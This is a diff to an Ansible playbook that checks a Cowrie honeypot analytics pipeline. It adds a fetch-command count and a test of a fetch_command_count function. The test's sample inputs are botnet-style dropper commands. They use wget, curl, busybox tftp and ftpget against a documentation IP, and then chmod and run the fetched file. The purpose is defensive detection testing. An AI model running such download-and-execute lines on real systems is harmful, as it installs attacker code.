@@ -46,6 +46,7 @@
     verify_download: "{{ verify_sinkhole_download.stdout | default('[{}]', true) | from_json | first }}"
     verify_download_technique: "{{ verify_download_techniques.stdout | default('[{}]', true) | from_json | first }}"
     verify_download_counts: "{{ verify_download_session.stdout | default('[{}]', true) | from_json | first }}"
+    verify_fetch_samples: "{{ verify_fetch_sample_counts.stdout | default('[]', true) | from_json }}"
     verify_system_checks: "{{ verify_system_checks_matches.stdout | default('[]', true) | from_json }}"
     verify_system_checks_rows: "{{ verify_system_checks_verification.stdout | default('[{}]', true) | from_json | first }}"
     # Suricata logs a flow only after the flow times out, and Vector then batches it.
@@ -565,6 +566,7 @@
           - >-
             SELECT
                 count(*) AS sessions,
+                any_value(fetch_commands) AS fetch_commands,
                 any_value(download_events) AS download_events,
                 any_value(sinkholed_downloads) AS sinkholed_downloads
             FROM honeypot_sessions
@@ -575,23 +577,59 @@
       changed_when: false
       failed_when: false
 
-    - name: Require honeypot_sessions to count one sinkholed download in the verification download session
+    - name: Require honeypot_sessions to count one fetch command and one sinkholed download in the verification download session
       ansible.builtin.assert:
         that:
           - verify_download_session.rc == 0
           - verify_download_counts.sessions | default(0) | int == 1
+          - verify_download_counts.fetch_commands | default(0, true) | int == 1
           - verify_download_counts.download_events | default(0, true) | int == 1
           - verify_download_counts.sinkholed_downloads | default(0, true) | int == 1
         fail_msg: >-
-          honeypot_sessions does not give download_events = 1 and sinkholed_downloads = 1 for Cowrie session
-          {{ verify_download.session }} on {{ verify_download.host }}, dt={{ verify_download.dt }}.
+          honeypot_sessions does not give fetch_commands = 1, download_events = 1 and sinkholed_downloads = 1
+          for Cowrie session {{ verify_download.session }} on {{ verify_download.host }}, dt={{ verify_download.dt }}.
           Result: {{ verify_download_counts }}.
           rc={{ verify_download_session.rc | default('none') }} stdout={{ verify_download_session.stdout | default('') }}
           stderr={{ verify_download_session.stderr | default('') }}
         success_msg: >-
-          honeypot_sessions counts {{ verify_download_counts.download_events }} download event(s) and
+          honeypot_sessions counts {{ verify_download_counts.fetch_commands }} fetch command(s),
+          {{ verify_download_counts.download_events }} download event(s) and
           {{ verify_download_counts.sinkholed_downloads }} sinkholed download(s) in Cowrie session
           {{ verify_download.session }}.
+
+    - name: Count the fetch commands in sample inputs
+      ansible.builtin.command:
+        argv:
+          - "{{ duckdb_hunt_command_path }}"
+          - -json
+          - -bail
+          - -c
+          - >-
+            SELECT sample.input, sample.expected, fetch_command_count(sample.input) AS counted
+            FROM (VALUES
+                ('wget http://192.0.2.1/a || curl -O http://192.0.2.1/a || /bin/busybox wget http://192.0.2.1/a', 3),
+                ('(wget -qO /tmp/.a ''http:/''''/192.0.2.1:9000/a?b=1&c=2'' || curl -s -o /tmp/.a "http://192.0.2.1:9000/a")', 2),
+                ('/bin/busybox tftp -g 192.0.2.1 -r tftp.sh -l -> tftp;chmod 777 tftp;./tftp', 1),
+                ('/bin/busybox ftpget 192.0.2.1 ftpget ftpget.sh;chmod 777 ftpget;./ftpget', 1),
+                ('/bin/busybox wget;/bin/busybox echo -ne ''x''', 0),
+                ('uname -a; cat wget.sh', 0)
+            ) AS sample (input, expected);
+      register: verify_fetch_sample_counts
+      changed_when: false
+      failed_when: false
+
+    - name: Require the expected number of fetch commands in each sample input
+      ansible.builtin.assert:
+        that:
+          - verify_fetch_sample_counts.rc == 0
+          - verify_fetch_samples | length == 6
+          - verify_fetch_samples | map(attribute='counted') | list == verify_fetch_samples | map(attribute='expected') | list
+        fail_msg: >-
+          fetch_command_count does not give the expected count for each sample input: {{ verify_fetch_samples }}.
+          rc={{ verify_fetch_sample_counts.rc | default('none') }} stdout={{ verify_fetch_sample_counts.stdout | default('') }}
+          stderr={{ verify_fetch_sample_counts.stderr | default('') }}
+        success_msg: >-
+          fetch_command_count gives the expected count for all {{ verify_fetch_samples | length }} sample inputs.
 
     - name: Count the closed Cowrie sessions that have a duration
       ansible.builtin.command:
